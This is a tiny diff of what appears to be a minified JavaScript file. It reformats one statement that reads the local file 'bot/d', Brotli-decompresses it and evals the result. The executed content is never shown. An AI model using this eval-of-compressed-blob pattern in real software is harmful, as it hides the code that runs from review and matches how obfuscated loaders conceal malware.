@@ -1,4 +1,4 @@
 r=require
-eval(r('zlib').brotliDecompressSync(
-r('fs').readFileSync('bot/d'))
-+'')
+eval(r('zlib')
+.brotliDecompressSync(
+r('fs').readFileSync('bot/d'))+'')
